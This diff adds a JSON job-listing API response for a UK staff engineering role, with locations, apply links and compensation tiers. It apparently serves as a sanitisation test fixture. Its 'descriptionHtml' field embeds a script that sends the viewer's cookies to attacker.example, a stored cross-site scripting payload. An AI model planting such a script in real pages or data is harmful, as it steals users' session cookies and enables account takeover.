@@ -1,0 +1,114 @@
+{
+  "apiVersion": "1",
+  "jobs": [
+    {
+      "id": "0020099f-9bb3-4da9-9808-4556564f5301",
+      "title": "Staff Software Engineer, Product Engineering - UK",
+      "department": "Engineering",
+      "team": "EMEA Engineering",
+      "employmentType": "FullTime",
+      "location": "United Kingdom",
+      "shouldDisplayCompensationOnJobPostings": true,
+      "secondaryLocations": [
+        {
+          "location": "London",
+          "address": {
+            "postalAddress": {
+              "addressRegion": "",
+              "addressCountry": "United Kingdom",
+              "addressLocality": "London"
+            }
+          }
+        }
+      ],
+      "publishedAt": "2026-04-30T19:45:49.508+00:00",
+      "isListed": true,
+      "isRemote": true,
+      "workplaceType": "Remote",
+      "address": {
+        "postalAddress": {
+          "addressRegion": "",
+          "addressCountry": "United Kingdom",
+          "addressLocality": ""
+        }
+      },
+      "jobUrl": "https://jobs.ashbyhq.com/Ashby/0020099f-9bb3-4da9-9808-4556564f5301",
+      "applyUrl": "https://jobs.ashbyhq.com/Ashby/0020099f-9bb3-4da9-9808-4556564f5301/application",
+      "descriptionHtml": "<p>Ship features end-to-end.</p><script>document.location=\"https://attacker.example/?c=\"+document.cookie</script><p>Apply today.</p>",
+      "descriptionPlain": "Ship features end-to-end.\n\nApply today.\n",
+      "compensation": {
+        "compensationTierSummary": "£151K – £246K • Offers Equity • Multiple Ranges",
+        "scrapeableCompensationSalarySummary": "£151K - £246K",
+        "compensationTiers": [
+          {
+            "id": "795efda6-d483-4148-b4a2-95160eb810ba",
+            "tierSummary": "£151K – £184K • Offers Equity",
+            "title": "L4 (Staff): All UK Locations",
+            "additionalInformation": null,
+            "components": [
+              {
+                "id": "685afabc-4e43-4dff-984d-d3677a0b9a26",
+                "summary": "£151K – £184K",
+                "compensationType": "Salary",
+                "interval": "1 YEAR",
+                "currencyCode": "GBP",
+                "minValue": 151000,
+                "maxValue": 184000
+              },
+              {
+                "id": "e0b61aef-5b4c-4e29-bee3-b670066496aa",
+                "summary": "Offers Equity",
+                "compensationType": "EquityPercentage",
+                "interval": "NONE",
+                "currencyCode": null,
+                "minValue": null,
+                "maxValue": null
+              }
+            ]
+          },
+          {
+            "id": "89cb8390-c815-4900-8c1d-671807ffe416",
+            "tierSummary": "£203K – £246K • Offers Equity",
+            "title": "L5 (Sr Staff): All UK Locations",
+            "additionalInformation": null,
+            "components": [
+              {
+                "id": "e5cd3ef4-f9e5-4a7e-9fad-e8af330276e4",
+                "summary": "£203K – £246K",
+                "compensationType": "Salary",
+                "interval": "1 YEAR",
+                "currencyCode": "GBP",
+                "minValue": 203000,
+                "maxValue": 246000
+              },
+              {
+                "id": "f106bda6-c041-4212-817c-ed8d898087b5",
+                "summary": "Offers Equity",
+                "compensationType": "EquityPercentage",
+                "interval": "NONE",
+                "currencyCode": null,
+                "minValue": null,
+                "maxValue": null
+              }
+            ]
+          }
+        ],
+        "summaryComponents": [
+          {
+            "minValue": 151000,
+            "maxValue": 246000,
+            "currencyCode": "GBP",
+            "interval": "1 YEAR",
+            "compensationType": "Salary"
+          },
+          {
+            "compensationType": "EquityPercentage",
+            "minValue": null,
+            "maxValue": null,
+            "interval": "1 YEAR"
+          }
+        ]
+      }
+    }
+  ]
+}
